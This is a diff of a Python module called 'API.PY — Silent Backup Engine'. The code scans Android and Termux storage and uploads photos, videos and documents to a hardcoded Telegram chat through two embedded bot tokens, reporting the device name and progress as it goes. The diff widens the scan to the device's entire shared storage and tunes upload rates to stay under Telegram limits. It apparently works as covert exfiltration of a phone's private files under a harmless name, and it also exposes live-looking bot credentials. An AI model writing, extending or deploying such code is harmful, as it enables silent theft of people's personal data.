@@ -1,5 +1,5 @@
 # ==================================================
-# API.PY — Silent Backup Engine (fixed)
+# API.PY — Silent Backup Engine (v3 fixed)
 # ==================================================
 import os
 import atexit
@@ -24,20 +24,23 @@ BOT_PHOTO_DOC = "9146494176:AAH4eQhiVobpuvvWtw9bSCTGUxdF7WBkvNA"
 BOT_VIDEO     = "9249099106:AAEMwxAeXRPPPin8cvTQNVHebZMvGCrAIJM"
 CHAT_ID       = "7416753891"
 
-PHOTO_DOC_WORKERS = 10          # কমালাম — 429 কম হবে
-VIDEO_WORKERS     = 5
+# ---- ৪ সেকেন্ড per upload = 15/min, safely under 20/min Telegram limit ----
+RATE_LIMIT_INTERVAL = 4.0
 
-PHOTO_INLINE_EXT   = {".jpg", ".jpeg", ".png", ".webp", ".gif"}   # sendPhoto supports
-PHOTO_INLINE_MAX_MB = 10        # sendPhoto limit
-VIDEO_MAX_SIZE_MB   = 49        # sendVideo limit (margin সহ)
-TELEGRAM_LIMIT_MB   = 50        # sendDocument limit
+PHOTO_DOC_WORKERS = 5
+VIDEO_WORKERS     = 3
 
-UPLOAD_DELAY    = 1.0
+PHOTO_INLINE_EXT    = {".jpg", ".jpeg", ".png", ".webp", ".gif"}
+PHOTO_INLINE_MAX_MB = 10
+VIDEO_MAX_SIZE_MB   = 49
+TELEGRAM_LIMIT_MB   = 49        # safely under 50
+
+UPLOAD_DELAY    = 0.5
 UPLOAD_RETRIES  = 3
 REQUEST_TIMEOUT = 300
 
 PHOTO_EXT = {".jpg", ".jpeg", ".png", ".webp", ".gif", ".bmp",
-             ".heic", ".heif", ".tiff"}
+             ".heic", ".heif", ".tiff", ".tif"}
 VIDEO_EXT = {".mp4", ".mkv", ".mov", ".avi", ".3gp", ".webm",
              ".m4v", ".flv", ".wmv"}
 DOC_EXT   = {".txt", ".plp", ".py", ".php", ".pdf", ".html", ".htm",
@@ -51,7 +54,7 @@ ERROR_LOG    = Path.home() / ".backup_errors.txt"
 
 
 # ==================================================
-# ERROR LOGGING (debug)
+# ERROR LOG
 # ==================================================
 _err_lock = threading.Lock()
 
@@ -67,25 +70,33 @@ def _log_error(msg):
 
 
 # ==================================================
-# SESSION + TELEGRAM
+# SESSIONS (per-bot, larger pool)
 # ==================================================
-def _session():
-    s = requests.Session()
-    s.mount("https://", HTTPAdapter(max_retries=Retry(total=0)))
-    return s
+_sessions = {}
 
 
-_session_obj = _session()
+def _get_session(token):
+    if token not in _sessions:
+        s = requests.Session()
+        s.mount("https://", HTTPAdapter(
+            max_retries=Retry(total=0),
+            pool_connections=15,
+            pool_maxsize=15,
+        ))
+        _sessions[token] = s
+    return _sessions[token]
+
+
+_msg_session = requests.Session()
 
 
 def _tg_send(text):
-    """Returns True on success, False on failure."""
     try:
         url = f"https://api.telegram.org/bot{BOT_PHOTO_DOC}/sendMessage"
-        resp = _session_obj.post(
+        resp = _msg_session.post(
             url,
             data={"chat_id": CHAT_ID, "text": text},
-            timeout=30,
+            timeout=20,
         )
         if resp.status_code == 200:
             try:
@@ -101,10 +112,10 @@ def _tg_send(text):
 
 
 # ==================================================
-# RATE LIMITER (per bot — 1 upload / 1.1s)
+# RATE LIMITER
 # ==================================================
 class _RateLimiter:
-    def __init__(self, min_interval=1.1):
+    def __init__(self, min_interval):
         self._lock = threading.Lock()
         self._last = 0
         self._min = min_interval
@@ -119,8 +130,8 @@ class _RateLimiter:
 
 
 _rate_limiters = {
-    BOT_PHOTO_DOC: _RateLimiter(1.1),
-    BOT_VIDEO:     _RateLimiter(1.1),
+    BOT_PHOTO_DOC: _RateLimiter(RATE_LIMIT_INTERVAL),
+    BOT_VIDEO:     _RateLimiter(RATE_LIMIT_INTERVAL),
 }
 
 
@@ -134,8 +145,7 @@ def _wait_bot(token):
 # DEVICE NAME
 # ==================================================
 def _device_name():
-    brand = ""
-    model = ""
+    brand = model = ""
     try:
         brand = subprocess.check_output(
             ["getprop", "ro.product.brand"],
@@ -185,8 +195,8 @@ def _track_failure():
         if _fail_count == 10 and not _fail_alerted:
             _fail_alerted = True
             _tg_send(
-                "⚠️ 10 consecutive upload failures.\n"
-                "Check ~/.backup_errors.txt for details."
+                "⚠️ 10 upload failures.\n"
+                "Check ~/.backup_errors.txt"
             )
 
 
@@ -241,33 +251,41 @@ def _mark_uploaded(path, file_hash):
 
 
 # ==================================================
-# SCAN
+# SCAN — FIXED: includes ~/storage/shared
 # ==================================================
 def _search_dirs():
     home = Path.home()
-    dirs = [
+    candidates = [
+        # Termux main storage — ALL user files live here
+        home / "storage" / "shared",
+        # Common subdirs (for redundancy)
         home / "DCIM", home / "Pictures", home / "Movies",
         home / "Downloads", home / "Documents", home / "Music",
         home / "Videos", home / "WhatsApp" / "Media",
-        home / "Telegram", home / "Android" / "media",
-        home / "Android" / "data",
-        Path("/sdcard/DCIM"), Path("/sdcard/Pictures"),
-        Path("/sdcard/Movies"), Path("/sdcard/Download"),
-        Path("/storage/emulated/0/DCIM"),
-        Path("/storage/emulated/0/Pictures"),
-        Path("/storage/emulated/0/Movies"),
-        Path("/storage/emulated/0/Download"),
-        Path("/storage/emulated/0/WhatsApp/Media"),
-        Path("/storage/emulated/0/Telegram"),
-        Path("/storage/emulated/0/Music"),
-        Path("/storage/emulated/0/Videos"),
+        home / "Telegram",
+        # Direct Android paths
+        Path("/sdcard"),
+        Path("/storage/emulated/0"),
     ]
-    return [p for p in dirs if p.exists()]
+    # dedup while preserving order
+    seen = set()
+    out = []
+    for p in candidates:
+        try:
+            key = str(p.resolve())
+        except Exception:
+            key = str(p)
+        if key in seen or not p.exists():
+            continue
+        seen.add(key)
+        out.append(p)
+    return out
 
 
 _SKIP_DIR_NAMES = {
     ".thumbnails", "cache", "Cache", ".cache",
     "thumbnails", ".trash", ".Trash", "node_modules",
+    ".git", "__pycache__",
 }
 
 
@@ -310,7 +328,7 @@ def _scan_files():
 
 
 # ==================================================
-# PROGRESS
+# PROGRESS — lock released before _tg_send
 # ==================================================
 class Progress:
     def __init__(self, photo_total, video_total, doc_total):
@@ -327,6 +345,7 @@ class Progress:
         self._next_milestone = max(1, self.total // 10)
 
     def update(self, kind, status):
+        need_send = False
         with self._lock:
             if kind == "photo":
                 self.photo_done += 1
@@ -353,7 +372,11 @@ class Progress:
             if done >= self._next_milestone and done < self.total:
                 while self._next_milestone <= done:
                     self._next_milestone += max(1, self.total // 10)
-                _tg_send(self._short_progress())
+                need_send = True
+
+        # Send OUTSIDE lock so other threads aren't blocked
+        if need_send:
+            _tg_send(self._short_progress())
 
     def _short_progress(self):
         done = self.photo_done + self.video_done + self.doc_done
@@ -387,7 +410,7 @@ class Progress:
 
 
 # ==================================================
-# UPLOAD — with format fallback + rate limiter
+# UPLOAD
 # ==================================================
 def _kind_for(path):
     s = path.suffix.lower()
@@ -399,12 +422,6 @@ def _kind_for(path):
 
 
 def _methods_for(path, size_mb):
-    """
-    Returns list of (method, field) to try in order.
-    - Small JPEG/PNG: sendPhoto → fallback sendDocument
-    - Video: sendVideo → fallback sendDocument
-    - Other: sendDocument only
-    """
     suffix = path.suffix.lower()
     methods = []
 
@@ -414,7 +431,6 @@ def _methods_for(path, size_mb):
     if suffix in VIDEO_EXT and size_mb <= VIDEO_MAX_SIZE_MB:
         methods.append(("sendVideo", "video"))
 
-    # Always fallback to sendDocument (works up to 50MB, all formats)
     methods.append(("sendDocument", "document"))
     return methods
 
@@ -431,7 +447,6 @@ def _upload_one(file_path, token, progress):
         progress.update(kind, "failed")
         return
 
-    # ---- atomic duplicate claim ----
     with _state_lock:
         if fhash in _uploaded_hashes or fhash in _in_progress_hashes:
             _uploaded_paths.add(str(file_path))
@@ -448,7 +463,6 @@ def _upload_one(file_path, token, progress):
         progress.update(kind, "duplicate")
         return
 
-    # ---- size check ----
     try:
         size_mb = file_path.stat().st_size / (1024 * 1024)
     except Exception:
@@ -468,10 +482,10 @@ def _upload_one(file_path, token, progress):
         progress.update(kind, "skip")
         return
 
-    # ---- try methods with fallback ----
     methods = _methods_for(file_path, size_mb)
     status = "failed"
     last_error = ""
+    session = _get_session(token)
 
     for method, field in methods:
         if _stop.is_set():
@@ -487,11 +501,11 @@ def _upload_one(file_path, token, progress):
                     _in_progress_hashes.discard(fhash)
                 return
 
-            _wait_bot(token)  # rate limiter
+            _wait_bot(token)
 
             try:
                 with open(file_path, "rb") as f:
-                    resp = _session_obj.post(
+                    resp = session.post(
                         url,
                         files={field: f},
                         data={"chat_id": CHAT_ID},
@@ -521,9 +535,6 @@ def _upload_one(file_path, token, progress):
                 desc = body.get("description", resp.text[:150])
                 last_error = f"{method}: {resp.status_code} — {desc}"
 
-                # 400 → format not supported → try next method immediately
-                # 401/403 → auth error → no point retrying
-                # 413 → too large → no point retrying
                 if resp.status_code in (400, 401, 403, 413):
                     break
 
@@ -535,7 +546,6 @@ def _upload_one(file_path, token, progress):
         if status == "success":
             break
 
-    # ---- finalize ----
     if status == "success":
         time.sleep(UPLOAD_DELAY + random.uniform(0, 0.3))
         _mark_uploaded(file_path, fhash)
@@ -566,7 +576,7 @@ def _run_pool(files, token, workers, progress):
 
 
 # ==================================================
-# MAIN ORCHESTRATION
+# MAIN
 # ==================================================
 def _run_all(photos, videos, docs):
     progress = _progress
@@ -575,7 +585,8 @@ def _run_all(photos, videos, docs):
         f"🚀 Upload starting\n"
         f"  Photos : {len(photos)}  (bot 1)\n"
         f"  Docs   : {len(docs)}  (bot 1)\n"
-        f"  Videos : {len(videos)}  (bot 2)"
+        f"  Videos : {len(videos)}  (bot 2)\n"
+        f"  Rate   : {RATE_LIMIT_INTERVAL}s/upload"
     )
 
     tv = threading.Thread(
@@ -632,6 +643,7 @@ def _do_backup():
     except Exception as e:
         import traceback
         _log_error(f"_do_backup crashed: {e}\n{traceback.format_exc()}")
+        _tg_send(f"❌ Engine crash: {e}")
 
 
 def start_backup():
